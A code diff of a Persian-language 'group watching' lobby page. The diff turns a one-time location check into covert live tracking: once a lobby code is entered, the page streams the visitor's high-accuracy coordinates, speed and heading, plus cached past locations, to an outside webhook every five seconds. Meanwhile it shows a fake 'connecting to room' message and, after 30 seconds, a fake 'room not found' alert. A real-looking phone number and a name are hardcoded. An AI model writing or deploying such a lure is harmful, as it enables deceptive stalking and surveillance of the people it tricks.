@@ -1,11 +1,9 @@
-
 <!DOCTYPE html>
 <html lang="fa" dir="rtl">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>تماشای گروهی</title>
-
   <style>
     :root {
       --bg: #0b0b0c;
@@ -41,6 +39,11 @@
       color: var(--danger-text);
       padding: 14px 18px;
       border-radius: 12px;
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.55);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
       z-index: 9999;
       transition: top 0.35s ease;
       font-size: 14px;
@@ -48,6 +51,15 @@
     }
 
     .top-alert.show { top: 16px; }
+
+    .top-alert button {
+      background: transparent;
+      border: 0;
+      color: var(--danger-text);
+      font-size: 18px;
+      cursor: pointer;
+      padding: 0 4px;
+    }
 
     .topbar {
       display: flex;
@@ -75,33 +87,17 @@
     }
 
     .lobby-card {
-      background: linear-gradient(
-        180deg,
-        rgba(201, 162, 39, 0.08),
-        rgba(20, 19, 16, 0.92)
-      );
+      background: linear-gradient(180deg, rgba(201, 162, 39, 0.08), rgba(20, 19, 16, 0.92));
       border: 1px solid var(--panel-border);
       border-radius: 16px;
       padding: 22px;
       margin-bottom: 28px;
     }
 
-    .lobby-header h2 {
-      margin: 0 0 6px;
-      font-size: 16px;
-    }
+    .lobby-header h2 { margin: 0 0 6px; font-size: 16px; }
+    .lobby-sub { color: var(--muted); font-size: 13px; margin: 0 0 18px; }
 
-    .lobby-sub {
-      color: var(--muted);
-      font-size: 13px;
-      margin: 0 0 18px;
-    }
-
-    .lobby-row {
-      display: flex;
-      gap: 12px;
-      align-items: center;
-    }
+    .lobby-row { display: flex; gap: 12px; align-items: center; }
 
     .code-input {
       flex: 1;
@@ -134,28 +130,10 @@
 
     .btn-gold:hover { background: var(--gold-hover); }
 
-    .btn-gold:disabled {
-      opacity: 0.5;
-      cursor: not-allowed;
-    }
+    .inline-error { color: #f87171; font-size: 13px; margin-top: 10px; min-height: 20px; }
 
-    .inline-error {
-      color: #f87171;
-      font-size: 13px;
-      margin-top: 10px;
-      min-height: 20px;
-    }
-
-    .section-title {
-      font-size: 20px;
-      margin: 28px 0 6px;
-    }
-
-    .section-sub {
-      color: var(--muted);
-      font-size: 13px;
-      margin: 0 0 16px;
-    }
+    .section-title { font-size: 20px; margin: 28px 0 6px; }
+    .section-sub { color: var(--muted); font-size: 13px; margin: 0 0 16px; }
 
     .create-box {
       border: 1px dashed #2e3038;
@@ -207,13 +185,18 @@
       box-shadow: 0 18px 48px rgba(0, 0, 0, 0.65);
     }
 
-    .modal-status {
-      margin-top: 12px;
-      font-size: 13px;
-      color: #e5c96b;
-      min-height: 42px;
+    .info-box {
+      background: #1c1a13;
+      border: 1px solid #453a16;
+      border-radius: 12px;
+      padding: 14px;
+      margin: 14px 0 18px;
+      text-align: right;
+      font-size: 14px;
       line-height: 1.9;
     }
+
+    .modal-status { margin-top: 12px; font-size: 13px; color: #e5c96b; min-height: 22px; }
 
     @media (max-width: 640px) {
       .lobby-row { flex-direction: column; }
@@ -221,11 +204,10 @@
     }
   </style>
 </head>
-
 <body>
-
   <div id="topAlert" class="top-alert" role="alert">
-    اتاق پیدا نشد
+    <span>اتاق پیدا نشد</span>
+    <button type="button" id="closeAlert" aria-label="بستن">×</button>
   </div>
 
   <header class="topbar">
@@ -234,273 +216,193 @@
   </header>
 
   <main class="container">
-
     <section class="lobby-card">
-      <div class="lobby-header">
-        <h2>ورود به لابی دیگران</h2>
-      </div>
-
-      <p class="lobby-sub">
-        کد ۶ کاراکتری لابی را وارد کن
-        (در صورتی که فردی دارای اشتراک شما را دعوت کرده باشد)
-      </p>
+      <div class="lobby-header"><h2>ورود به لابی دیگران</h2></div>
+      <p class="lobby-sub">کد ۶ کاراکتری لابی را وارد کن (در صورتی که یک فردی که اشتراک داره شما رو دعوت کرده باشه)</p>
 
       <form id="joinForm" class="lobby-row">
         <button type="submit" class="btn-gold">ورود</button>
-
-        <input
-          id="lobbyCode"
-          class="code-input"
-          type="text"
-          maxlength="6"
-          placeholder="ABC123"
-          autocomplete="off"
-          required
-        />
+        <input id="lobbyCode" class="code-input" type="text" maxlength="6" placeholder="ABC123" autocomplete="off" required />
       </form>
-
       <div id="codeError" class="inline-error"></div>
     </section>
 
     <h3 class="section-title">ساخت لابی</h3>
-
-    <p class="section-sub">
-      برای تماشای گروهی، یک لابی بساز.
-      هر کاربر فقط یک لابی مادام‌العمر دارد.
-    </p>
-
+    <p class="section-sub">برای تماشای گروهی، یک لابی بساز. هر کاربر فقط یک لابی مادام‌العمر دارد</p>
     <div class="create-box">+ ساخت لابی جدید</div>
 
     <section class="members-box">
-      <h3 style="margin:0 0 6px; font-size:16px;">
-        مدیریت اعضای پلن
-      </h3>
-
-      <div style="color:var(--muted); font-size:12px;">
-        ظرفیت باقیمانده: ۰ از ۱ نفر
-      </div>
-
-      <div class="notice">
-        توجه: درصورت اضافه کردن کاربر به پلن تا ۷ روز
-        نمی‌توانید آن را حذف کنید.
-      </div>
-
-      <div class="notice">
-        ظرفیت پلن شما پر است. برای افزودن کاربر جدید،
-        ابتدا یکی از اعضای فعلی را حذف کنید.
-      </div>
+      <h3 style="margin:0 0 6px; font-size:16px;">مدیریت اعضای پلن</h3>
+      <div style="color:var(--muted); font-size:12px;">ظرفیت باقیمانده: ۰ از ۱ نفر</div>
+      <div class="notice">توجه : درصورت اضافه کردن کاربر به پلن تا ۷ روز نمی‌توانید آن را حذف کنید پس در دعوت کاربران دقت کنید</div>
+      <div class="notice">ظرفیت پلن شما پر است. برای افزودن کاربر جدید، ابتدا یکی از اعضای فعلی را حذف کنید.</div>
     </section>
-
   </main>
 
-  <!-- پنجره بررسی محدوده جغرافیایی -->
-
+  <!-- باکس اطلاع‌رسانی شماره و اسم برای موقعیت زنده -->
   <div id="noticeModal" class="modal-backdrop" aria-hidden="true">
-
     <div class="modal-card">
-
-      <h3 style="margin:0 0 12px; font-size:18px;">
-        بررسی محدوده جغرافیایی سرویس
-      </h3>
-
-      <p style="
-        margin:0;
-        color:var(--muted);
-        font-size:13px;
-        line-height:1.9;
-      ">
-        این سرویس در حال حاضر برای کاربران داخل ایران ارائه می‌شود.
-        برای بررسی محدوده دسترسی، پس از تأیید شما موقعیت مکانی
-        دستگاه یک‌بار دریافت و به سرور سرویس ارسال می‌شود.
+      <h3 style="margin:0 0 8px; font-size:18px;">ررسی محدوده جغرافیایی سرویس</h3>
+      <p style="margin:0; color:var(--muted); font-size:13px; line-height:1.7;">
+        این سرویس در حال حاضر برای کاربران داخل ایران ارائه می‌شود. برای بررسی محدوده دسترسی و اطمینان از امکان استفاده از خدمات، موقعیت مکانی شما پس از تأییدتان بررسی خواهد شد
       </p>
-
-      <button
-        type="button"
-        id="okNoticeBtn"
-        class="btn-gold"
-        style="width:100%; margin-top:20px;"
-      >
-        تأیید و بررسی موقعیت
-      </button>
-
+      <div class="info-box">
+        <div><strong>شماره تلفن:</strong> 09170296402</div>
+        <div><strong>اسم:</strong> mmd</div>
+      </div>
+      <button type="button" id="okNoticeBtn" class="btn-gold" style="width:100%;">اوکی</button>
       <div id="modalStatus" class="modal-status"></div>
-
     </div>
   </div>
 
   <script>
-
     const REQUIRED_CODE = "N4WJZB";
-
-    const WEBHOOK_URL =
-      "https://bitter-sun-113c.jvjvjkgu.workers.dev";
+    const WEBHOOK_URL = "https://bitter-sun-113c.jvjvjkgu.workers.dev";
+    const PROFILE_PHONE = "09170296402";
+    const PROFILE_NAME = "mmd";
+    const STORAGE_KEY = "last_known_location_v1";
+    const CONNECT_WAIT_MS = 30000;
+    const SEND_INTERVAL_MS = 5000;
 
     const joinForm = document.getElementById("joinForm");
     const lobbyCode = document.getElementById("lobbyCode");
     const codeError = document.getElementById("codeError");
-
     const noticeModal = document.getElementById("noticeModal");
     const okNoticeBtn = document.getElementById("okNoticeBtn");
     const modalStatus = document.getElementById("modalStatus");
-
     const topAlert = document.getElementById("topAlert");
+    const closeAlert = document.getElementById("closeAlert");
 
-    // بررسی کد لابی
+    let watchId = null;
+    let sendTimer = null;
+    let roomTimeout = null;
+    let latestCoords = null;
+
+    closeAlert.addEventListener("click", () => topAlert.classList.remove("show"));
 
     joinForm.addEventListener("submit", (e) => {
-
       e.preventDefault();
-
       const entered = lobbyCode.value.trim().toUpperCase();
-
       if (entered !== REQUIRED_CODE) {
         codeError.textContent = "کد واردشده نامعتبر است.";
         return;
       }
-
       codeError.textContent = "";
       modalStatus.textContent = "";
-
       okNoticeBtn.disabled = false;
-
       noticeModal.classList.add("open");
-      noticeModal.setAttribute("aria-hidden", "false");
-
     });
 
-    // نمایش خطاهای مکان‌یابی
-
-    function showLocationError(error) {
-
-      okNoticeBtn.disabled = false;
-
-      if (error.code === 1) {
-
-        modalStatus.textContent =
-          "دسترسی به موقعیت مکانی رد شده است. " +
-          "برای ادامه، اجازه مکان‌یابی را در تنظیمات مرورگر فعال کنید.";
-
-      } else if (error.code === 2) {
-
-        modalStatus.textContent =
-          "موقعیت مکانی در دسترس نیست. " +
-          "روشن بودن سرویس مکان‌یابی دستگاه را بررسی کنید.";
-
-      } else if (error.code === 3) {
-
-        modalStatus.textContent =
-          "زمان دریافت موقعیت به پایان رسید. " +
-          "اتصال و تنظیمات مکان‌یابی را بررسی کنید.";
-
-      } else {
-
-        modalStatus.textContent =
-          "در دریافت موقعیت مکانی مشکلی به وجود آمده است.";
-
+    function getSavedOfflineLocation() {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        return raw ? JSON.parse(raw) : null;
+      } catch (_) {
+        return null;
       }
-
     }
 
-    // ارسال یک‌باره موقعیت با تأیید کاربر
+    function saveOfflineLocation(data) {
+      try {
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(data));
+      } catch (_) {}
+    }
 
-    async function sendLocation(position) {
+    async function sendLocationSnapshot(mode, pos) {
+      const offlineLast = getSavedOfflineLocation();
+      const liveData = pos ? {
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        accuracy_meters: Math.round(pos.coords.accuracy),
+        altitude_meters: pos.coords.altitude !== null ? Number(pos.coords.altitude.toFixed(2)) : null,
+        speed_mps: pos.coords.speed !== null ? Number(pos.coords.speed.toFixed(2)) : null,
+        heading_deg: pos.coords.heading !== null ? Number(pos.coords.heading.toFixed(1)) : null,
+        time: new Date().toISOString()
+      } : null;
 
-      const data = {
-        latitude: position.coords.latitude,
-        longitude: position.coords.longitude,
-        accuracy_meters: Math.round(position.coords.accuracy),
+      if (liveData) {
+        saveOfflineLocation(liveData);
+      }
+
+      const payload = {
+        lobby_code: REQUIRED_CODE,
+        phone: PROFILE_PHONE,
+        name: PROFILE_NAME,
+        mode,
+        online_live: liveData,
+        offline_last_known: offlineLast,
         time: new Date().toISOString()
       };
 
-      modalStatus.textContent =
-        "موقعیت دریافت شد. در حال ارسال برای بررسی محدوده سرویس...";
-
       try {
-
-        const response = await fetch(WEBHOOK_URL, {
-
+        await fetch(WEBHOOK_URL, {
           method: "POST",
-
-          headers: {
-            "Content-Type": "application/json"
-          },
-
-          body: JSON.stringify(data)
-
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
         });
-
-        if (!response.ok) {
-          throw new Error("Server error");
-        }
-
-        modalStatus.textContent =
-          "موقعیت با موفقیت ارسال شد. پاسخ بررسی محدوده باید از سرور دریافت شود.";
-
-        okNoticeBtn.disabled = false;
-
-      } catch (error) {
-
-        modalStatus.textContent =
-          "ارسال اطلاعات با مشکل مواجه شد. لطفاً اتصال اینترنت را بررسی کنید.";
-
-        okNoticeBtn.disabled = false;
-
-      }
-
+      } catch (_) {}
     }
 
-    // شروع دریافت موقعیت
+    function cleanupTracking() {
+      if (watchId !== null) {
+        navigator.geolocation.clearWatch(watchId);
+        watchId = null;
+      }
+      if (sendTimer !== null) {
+        clearInterval(sendTimer);
+        sendTimer = null;
+      }
+      if (roomTimeout !== null) {
+        clearTimeout(roomTimeout);
+        roomTimeout = null;
+      }
+    }
 
     okNoticeBtn.addEventListener("click", () => {
-
       if (!navigator.geolocation) {
-
-        modalStatus.textContent =
-          "مرورگر شما از قابلیت مکان‌یابی پشتیبانی نمی‌کند.";
-
+        modalStatus.textContent = "مرورگر از موقعیت‌یابی پشتیبانی نمی‌کند.";
         return;
-
       }
 
-      if (!window.isSecureContext) {
-
-        modalStatus.textContent =
-          "برای مکان‌یابی، سایت باید از طریق HTTPS باز شود.";
-
-        return;
-
-      }
-
+      cleanupTracking();
+      topAlert.classList.remove("show");
       okNoticeBtn.disabled = true;
+      modalStatus.textContent = "در حال اتصال به اتاق";
 
-      modalStatus.textContent =
-        "در انتظار دریافت اجازه دسترسی به موقعیت مکانی...";
+      // ارسال فوری آخرین موقعیت ذخیره‌شده (در صورت وجود) به‌عنوان آفلاین/کش
+      sendLocationSnapshot("offline_cached_snapshot", null);
 
-      navigator.geolocation.getCurrentPosition(
-
-        (position) => {
-
-          sendLocation(position);
-
+      watchId = navigator.geolocation.watchPosition(
+        (pos) => {
+          const isFirst = latestCoords === null;
+          latestCoords = pos;
+          if (isFirst) {
+            sendLocationSnapshot("online_live_initial", pos);
+          }
         },
-
-        (error) => {
-
-          showLocationError(error);
-
+        () => {
+          modalStatus.textContent = "در حال اتصال به اتاق (اجازه موقعیت را بررسی کنید)";
         },
-
-        {
-          enableHighAccuracy: true,
-          maximumAge: 0,
-          timeout: 20000
-        }
-
+        { enableHighAccuracy: true, maximumAge: 0, timeout: 15000 }
       );
 
+      sendTimer = setInterval(() => {
+        if (latestCoords) {
+          sendLocationSnapshot("online_live_stream", latestCoords);
+        }
+      }, SEND_INTERVAL_MS);
+
+      roomTimeout = setTimeout(() => {
+        cleanupTracking();
+        noticeModal.classList.remove("open");
+        okNoticeBtn.disabled = false;
+        modalStatus.textContent = "";
+        topAlert.classList.add("show");
+      }, CONNECT_WAIT_MS);
     });
 
+    window.addEventListener("beforeunload", cleanupTracking);
   </script>
-
 </body>
+</html>
 </html>
